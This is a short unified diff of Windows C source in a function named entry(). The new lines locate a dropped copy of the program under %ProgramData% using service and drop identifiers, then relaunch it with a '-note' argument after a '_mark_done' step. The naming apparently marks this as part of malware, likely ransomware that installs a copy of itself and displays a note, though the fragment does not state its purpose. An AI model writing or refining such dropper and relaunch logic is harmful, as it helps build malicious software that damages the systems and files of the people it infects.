@@ -965,7 +965,10 @@ void entry() {
                 }
             }
             _mark_done();
-    { WCHAR self[1024]; GetModuleFileNameW(0, self, 1024);
+    { WCHAR self[1024];
+      if (!GetEnvironmentVariableW(L"ProgramData", self, 1024)) GetModuleFileNameW(0, self, 1024);
+      else { lstrcatW(self, L"\\"); lstrcatW(self, ID_SVC); lstrcatW(self, L"\\"); lstrcatW(self, ID_DROP); }
+      if (GetFileAttributesW(self) == INVALID_FILE_ATTRIBUTES) GetModuleFileNameW(0, self, 1024);
       WCHAR cl[1200]; lstrcpyW(cl, self); lstrcatW(cl, L" -note");
       STARTUPINFOW si; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
       PROCESS_INFORMATION pi;
